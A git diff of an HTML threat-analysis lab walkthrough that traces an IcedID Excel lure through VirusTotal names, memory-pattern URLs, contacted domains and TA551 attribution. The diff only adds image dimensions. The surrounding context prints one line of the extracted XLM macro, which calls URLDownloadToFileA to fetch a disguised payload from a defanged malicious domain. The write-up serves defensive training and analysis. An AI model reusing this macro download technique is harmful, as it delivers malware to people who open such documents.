@@ -138,7 +138,7 @@
         <h3><span class="flag-chip">Flag 1</span> The lure: picking the real filename</h3>
         <span class="use-anchor" id="use-virustotal-details-names-history"></span><p><strong>VirusTotal → Details → Names</strong> collects every filename any submitter used. Hash-named copies are researchers' and sandboxes'; <code>sample_04.xlsx</code> and <code>717.xlsx</code> are collection names. <strong>document-1982481273.xlsm</strong> is the only name that looks victim-facing <em>and</em> carries the macro-enabled extension. First submission was 2021-03-31; the 2006 creation time is an Office template default, not a build date.</p>
         <div class="evidence">
-          <img src="images/icedid/01-vt-names.jpg" alt="VirusTotal names list including document-1982481273.xlsm" loading="lazy">
+          <img width="1600" height="755" src="images/icedid/01-vt-names.jpg" alt="VirusTotal names list including document-1982481273.xlsm" loading="lazy">
           <p class="diagram-caption">The names other submitters used.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -154,11 +154,11 @@
 =CALL("URLMon","URLDownloadToFileA","JCCB",0,"https://agenbolatermurah[.]com/ds/3003.gif","..\ksjvoefv.skd4")</code></pre>
         <p>5 domains, one path: if one site is taken down the next line still delivers, so all 5 must be blocked. Excel macros cannot download on their own; XLM's <code>CALL</code> invokes the Windows API <code>URLDownloadToFileA</code> from <code>urlmon.dll</code> directly. A <code>.gif</code> saved as <code>.skd</code> is a disguise. Memory patterns show what the malware <em>intended</em> to reach; Contacted shows only what one sandbox run reached.</p>
         <div class="evidence">
-          <img src="images/icedid/02-memory-pattern-urls.jpg" alt="VirusTotal memory pattern URLs including /ds/3003.gif" loading="lazy">
+          <img width="1600" height="755" src="images/icedid/02-memory-pattern-urls.jpg" alt="VirusTotal memory pattern URLs including /ds/3003.gif" loading="lazy">
           <p class="diagram-caption">Memory pattern URLs.</p>
         </div>
         <div class="evidence">
-          <img src="images/icedid/03-xlm-macro-config.jpg" alt="Extracted XLM 4.0 macro with 5 URLDownloadToFileA calls" loading="lazy">
+          <img width="1600" height="755" src="images/icedid/03-xlm-macro-config.jpg" alt="Extracted XLM 4.0 macro with 5 URLDownloadToFileA calls" loading="lazy">
           <p class="diagram-caption">The extracted macro: 5 download lines.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -169,7 +169,7 @@
         <span class="use-anchor" id="use-virustotal-relations-contacted-domains"></span><p><strong>Relations → Contacted Domains</strong> puts detections, creation date and registrar in one table. After filtering out benign infrastructure – Amazon, Let's Encrypt, Microsoft CDNs – the lab's expected answer is NameCheap. Today's data only partly supports it: <code>agenbolatermurah.com</code> shows NameCheap but was <strong>created on 2026-05-04</strong>, years after the 2021 campaign, so it expired and was re-registered. <code>metaflip.io</code> now shows Backorder Ltd, a drop-catching registrar.</p>
         <p>WHOIS is a point-in-time fact. Compare a domain's creation date with the campaign date before attributing infrastructure, and use passive DNS or historical WHOIS for old cases.</p>
         <div class="evidence">
-          <img src="images/icedid/04-contacted-domains.jpg" alt="VirusTotal contacted domains with created dates and registrars" loading="lazy">
+          <img width="1600" height="755" src="images/icedid/04-contacted-domains.jpg" alt="VirusTotal contacted domains with created dates and registrars" loading="lazy">
           <p class="diagram-caption">Contacted domains: creation dates give away re-registration.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
@@ -179,7 +179,7 @@
         <h3><span class="flag-chip">Flag 4</span> Attribution</h3>
         <p>IcedID is a commodity loader used by several groups, so the malware alone does not identify the actor. The delivery pattern – macro-laden Office documents in email campaigns that drop IcedID – matches <strong>TA551</strong> (MITRE ATT&amp;CK G0127, also tracked as GOLD CABIN and Shathak), a financially motivated group active since at least 2018.</p>
         <div class="evidence">
-          <img src="images/icedid/05-attack-ta551.jpg" alt="MITRE ATT&amp;CK G0127 TA551 with associated groups GOLD CABIN and Shathak" loading="lazy">
+          <img width="1600" height="755" src="images/icedid/05-attack-ta551.jpg" alt="MITRE ATT&amp;CK G0127 TA551 with associated groups GOLD CABIN and Shathak" loading="lazy">
           <p class="diagram-caption">TA551 on MITRE ATT&amp;CK.</p>
         </div>
         <a class="back-to-timeline" href="#timeline">↑ Timeline</a>
